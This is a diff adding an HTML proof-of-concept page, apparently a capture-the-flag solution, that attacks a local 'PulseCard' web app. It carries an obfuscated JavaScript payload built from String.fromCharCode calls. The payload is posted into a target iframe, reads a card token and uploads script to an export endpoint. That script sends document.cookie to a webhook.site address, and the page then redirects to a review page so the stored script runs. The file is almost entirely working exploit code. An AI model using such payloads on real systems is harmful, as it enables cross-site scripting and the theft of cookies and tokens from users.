@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>PulseCard PoC</title>
+</head>
+<body>
+    <h1>PulseCard Exploit</h1>
+    <p id="log"></p>
+    
+    <iframe id="target" name="target" src="http://localhost:5000/preview"></iframe>
+    
+    <iframe sandbox="allow-scripts" srcdoc="<script>
+        const payload = (
+            '([][String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114)])' +
+            '[String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114)]' +
+            '(String.fromCharCode(114,101,116,117,114,110,32,116,104,105,115))()' +
+            '.fetch(\"/export\",{' +
+            'method:\"POST\",' +
+            'headers:{' +
+            '\"X-Card-Token\":' +
+            '([][String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114)])' +
+            '[String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114)]' +
+            '(String.fromCharCode(114,101,116,117,114,110,32,116,104,105,115))()' +
+            '[\"CARD_TOKEN\"],' +
+            '\"Content-Type\":\"application/javascript\"' +
+            '},' +
+            'body:\"fetch(\\\\\\\"https://webhook.site/06d38d63-1ece-4170-9ba4-0a4e53b9fda1?flag=\\\\\\\" + document.cookie)\"' +
+            '})' +
+            '.then(r=>r.text())' +
+            '.then(w=>parent.postMessage(w,\"*\"))' +
+            '.catch(e=>parent.postMessage(\"ERR:\"+e,\"*\"))'
+        );
+        
+        parent.frames['target'].postMessage(payload, '*');
+    </script>"></iframe>
+    
+    <script>
+    window.addEventListener('message', (e) => {
+        document.getElementById('log').innerHTML += '<br>Got: ' + e.data;
+        
+        if (String(e.data).endsWith('.js')) {
+            setTimeout(() => {
+                window.location.href = 'http://localhost:5000/review?widget=' + e.data;
+            }, 1000);
+        }
+    });
+    </script>
+</body>
+</html>
